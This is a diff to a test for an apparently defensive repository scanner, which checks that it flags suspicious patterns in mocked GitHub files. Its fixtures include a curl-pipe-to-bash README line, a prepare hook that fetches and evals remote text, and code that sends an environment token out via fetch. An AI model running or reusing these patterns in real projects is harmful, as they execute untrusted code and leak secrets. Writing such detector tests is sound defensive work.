@@ -13,6 +13,7 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
   let treeLimited = false;
   let savedPage = false;
   let responseFlow = false;
+  let assignment;
   let listener;
   const requests = [];
   vm.runInNewContext(bundle.outputFiles[0].text, {
@@ -25,12 +26,19 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
       if (url === "https://api.github.com/repos/team/demo/commits?per_page=1") return Response.json([{ sha }]);
       if (url === `https://api.github.com/repos/team/demo/git/trees/${sha}?recursive=1`) {
         if (treeLimited) return new Response(null, { status:429 });
+        if (assignment) return Response.json({ truncated: false, tree: Object.keys(assignment).map(path => ({
+          path, type: "blob", mode: "100644", size: assignment[path].length,
+        })) });
         return Response.json({ truncated: false, tree: savedPage ? [
           { type: "blob", mode: "100644", size: 65, path: "saved.html" },
           { type: "blob", mode: "100644", size: 150, path: "assets/saved.js.download" },
         ] : [] });
       }
       assert.ok(url.startsWith("https://raw.githubusercontent.com/team/demo/" + sha + "/"));
+      if (assignment) {
+        const text = assignment[url.split("/").at(-1)];
+        return text ? new Response(text) : new Response(null, { status: 404 });
+      }
       if (responseFlow) {
         if (url.endsWith("/package.json")) return Response.json({ scripts: { prepare: "node start.js" } });
         if (url.endsWith("/start.js")) return new Response('const body = await (await fetch("/example")).text();\neval(body);');
@@ -103,4 +111,19 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
     rule: "launchResponseEval",
     line: "2",
   });
+
+  sha = "e".repeat(40);
+  assignment = {
+    "README.md": "curl https://fixture.invalid/sample | bash",
+    "input.ts": "export const fixture = process.env.DEMO_TOKEN;",
+    "unused.ts": 'import {fixture} from "./input";\nfetch("/example", {body: fixture});',
+  };
+  const flow = await run();
+  assert.equal(flow.rule, "sourceFlow");
+  assert.equal(flow.path, "unused.ts");
+  assert.equal(flow.line, 2);
+  assert.equal(requests.filter(url => url.includes("/git/trees/" + sha)).length, 1);
+  sha = "f".repeat(40);
+  assignment = { "README.md": assignment["README.md"] };
+  assert.equal((await run()).rule, "readmePipe");
 });
